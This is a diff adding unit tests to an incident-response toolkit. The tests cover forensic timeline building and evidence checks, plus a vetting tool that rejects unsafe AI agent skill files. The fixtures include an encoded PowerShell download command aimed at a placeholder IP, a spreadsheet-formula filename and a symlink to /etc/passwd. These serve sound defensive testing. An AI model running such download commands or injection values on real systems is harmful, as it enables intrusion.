@@ -121,5 +121,58 @@ class T(unittest.TestCase):
         self.assertEqual((ask(b"ok").returncode, ask(b"ok").stdout), (0, b"")); self.assertEqual(ask(b"no spent").returncode, 2); self.assertEqual(ask(b"").returncode, 2); self.assertFalse(json.loads(ask(b"stop spent").stdout)["continue"])
 
 
+class TimelineAndSkills(unittest.TestCase):
+    def setUp(self):
+        import subprocess
+        self.tmp = tempfile.TemporaryDirectory(); self.d = Path(self.tmp.name); self.addCleanup(self.tmp.cleanup); here = PLASO.parent
+        self.env = {**os.environ, "RIR_PLASO_DIR": str(self.d / "db"), "RIR_SKILLS": str(self.d / "etc/skills")}; (self.d / "ev").mkdir(); (self.d / "etc").mkdir()
+        def do(tool, *a, ok=0, say=""):
+            r = subprocess.run([sys.executable, "-B", str(here / tool), *map(str, a)], env=self.env, capture_output=True, text=True, input=say, cwd=self.d); self.assertEqual(r.returncode, ok, r.stdout + r.stderr); return r.stdout + r.stderr
+        self.do = do
+
+    def rows(self, *rows, ok=0, **more):
+        (self.d / "t.json").write_text(json.dumps({"rows": rows, **more})); return self.do("rir-timeline", "build", self.d / "t.json", ok=ok)
+
+    def test_timeline_copies_the_raw_event_and_refuses_what_it_does_not_say(self):
+        import base64, zipfile
+        T = 1_600_485_600_123_000; command = base64.b64encode("iwr http://203.0.113.9/a.bin".encode("utf-16-le")).decode()
+        xml = f"<Event><System><EventID>4688</EventID><Channel>Security</Channel></System><EventData><Data Name='CommandLine'>powershell -enc {command}</Data><Data Name='P'>C:\\Temp\\a&amp;b.exe</Data></EventData></Event>"
+        plaso_file(self.d / "ev/PC1.plaso", [({"data_type": "windows:evtx:record", "event_identifier": 4688, "record_number": 7, "xml_string": xml}, [T, T], "\\Security.evtx"),
+            ({"data_type": "fs:stat:ntfs", "name": "=1+1.txt", "path_hints": ["\\Temp\\=1+1.txt"]}, [T - 10**6], "\\$MFT"), ({"data_type": "x:long", "text": "y" * 40_000}, [T + 10**6], "\\x"), ({"data_type": "x:none"}, [], "\\x")])
+        self.do("rir-plaso", "build", self.d / "ev"); row = lambda i, what, status="confirmed", **k: {"plaso": "pc1", "id": i, "what": what, "status": status, **k}
+        out = self.rows(row(3, "A long record was written"), row(1, r"Command run from C:\Temp\a&b.exe fetches http://203.0.113.9/a.bin", finding="P-1"), row(2, "File =1+1.txt appeared in Temp"),
+                        {"at": "2020-09-19T03:00:00Z", "host": "PC2", "what": "Somebody logged on here", "status": "suspected", "why": "The log was cleared"}, findings={"P-1": "Download"})
+        self.assertIn("4 rows, 3 confirmed, 1 suspected, 3 without a finding", out)
+        for bad, why in ((row(1, "Command run by evil.exe from 203.0.113.99"), "doesn't contain 203.0.113.99, evil.exe"), (row(1, "Seen as event 4624 here"), "doesn't contain 4624"), (row(4, "It has no time at all"), "has no time"), (row(9, "There is no such record"), "no record 9"),
+                         (row(1, "Somebody did this by hand", "suspected"), "needs \"why\""), ({"at": "2020-09-19T03:00:00Z", "host": "PC2", "what": "Somebody logged on here", "status": "confirmed"}, "can only be suspected"), (row(1, "Command was run", finding="P-2"), "P-2"), (row(1, "Command was run", raw="mine"), "unknown field raw")):
+            before = (self.d / "t.xlsx").read_bytes(); self.assertIn(why, self.rows(bad, ok=1)); self.assertEqual(before, (self.d / "t.xlsx").read_bytes())
+        try: import openpyxl
+        except ImportError: openpyxl = None
+        if openpyxl:
+            book = openpyxl.load_workbook(self.d / "t.xlsx"); s = book["Timeline"]; self.assertEqual([c.value for c in s[1]], ["Timestamp (UTC)", "Data type", "Finding or event description", "Confirmed or suspected", "Raw event log", "Finding ID"])
+            self.assertEqual([c.value for c in s[4]], ["2020-09-19 03:20:00.123", "Security 4688", r"[pc1] Command run from C:\Temp\a&b.exe fetches http://203.0.113.9/a.bin", "Confirmed", xml, "P-1"]); self.assertEqual(s["A2"].value, "2020-09-19 03:00:00.000"); self.assertTrue(all(c.data_type == "s" for r in s for c in r if c.value))
+            self.assertIn("cut here, 40,", s["E5"].value)
+            s["E4"] = "changed"; s["D2"] = "Confirmed"; s["A3"] = "2020-09-19 03:20:09.000"; book.save(self.d / "edited.xlsx")          # also the way Excel writes it
+            out = self.do("rir-timeline", "check", self.d / "edited.xlsx", ok=1); self.assertIn("the raw event was changed", out); self.assertIn("it has no record", out); self.assertIn("isn't in the record", out)
+        self.assertIn("4 rows read again from the evidence, 3 of them confirmed. Times", self.do("rir-timeline", "check", self.d / "t.xlsx"))
+        with zipfile.ZipFile(self.d / "t.xlsx") as z: self.assertNotIn(b"<f>", z.read("xl/worksheets/sheet1.xml"))
+
+    def test_only_a_clean_approved_skill_is_installed(self):
+        folder = self.d / "host-summary"; folder.mkdir(); text = "---\nname: host-summary\ndescription: Makes a one-page summary of a host. Use when asked for a host summary.\n---\n# Host summary\nWrite output/HOST.md.\n"
+        put = lambda t: (folder / "SKILL.md").write_text(t); put(text); self.assertIn("no problems", self.do("rir-skill", "check", folder))
+        for bad, why in (("Look at 10.0.0.5", "an address"), ("As in ir-2026-0001", "a case number"), ("See F-1a2b3c4d", "a finding"), ("Start with WS-07", "computer's name"), ("Hidden\u200bword", "hidden character"), ("a" * 40, "a hash"), ("Ask https://x.example/a", "a web address")):
+            put(text + bad); self.assertIn(why, self.do("rir-skill", "check", folder, ok=1)); self.assertIn(why, self.do("rir-skill", "add", folder, ok=1, say="y\n"))
+        put(text.replace("\n---\n#", "\nallowed-tools: Bash\n---\n#")); self.assertIn("only name and description", self.do("rir-skill", "check", folder, ok=1)); put(text)
+        (folder / "x.sh").write_text("id"); self.assertIn("only .md", self.do("rir-skill", "check", folder, ok=1)); (folder / "x.sh").unlink()
+        (folder / "x.md").symlink_to("/etc/passwd"); self.assertIn("Can't use", self.do("rir-skill", "add", folder, ok=1, say="y\n")); (folder / "x.md").unlink()
+        self.assertIn("Nothing was installed", self.do("rir-skill", "add", folder, ok=1, say="n\n")); self.assertEqual(self.do("rir-skill", "list"), "")
+        self.assertIn("Write output/HOST.md", self.do("rir-skill", "add", folder, say="y\n")); put(text + "More.\n"); self.assertIn("Replace host-summary", self.do("rir-skill", "add", folder, say="y\n")); self.assertIn("one-page", self.do("rir-skill", "list"))
+        self.assertIn("More.", (self.d / "etc/skills/host-summary/SKILL.md").read_text()); self.do("rir-skill", "remove", "host-summary", say="y\n"); self.assertEqual(self.do("rir-skill", "list"), "")
+
+    def test_our_own_skills_pass_and_agents_cannot_load_their_drafts(self):
+        for s in (PLASO.parent / "skills").iterdir(): self.assertIn("no problems", self.do("rir-skill", "check", s))
+        s = json.loads((PLASO.parent / "managed-settings.json").read_text()); self.assertEqual(s["strictPluginOnlyCustomization"], ["skills"]); self.assertTrue(s["disableBundledSkills"] and s["disableSkillShellExecution"])
+
+
 if __name__ == "__main__":
     unittest.main()
